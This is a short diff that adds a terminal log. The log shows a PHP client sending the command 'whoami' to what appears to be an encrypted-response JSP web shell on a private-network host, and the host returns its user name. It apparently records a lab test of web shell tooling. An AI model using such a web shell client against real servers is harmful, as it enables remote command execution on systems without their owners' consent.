@@ -1,0 +1,5 @@
+$ php work/jsp-connect/c6e_send.php http://192.168.142.137:8080/c6e_cmd_encresp.jsp whoami
+CMD: whoami
+---
+desktop-eju536h\vm
+
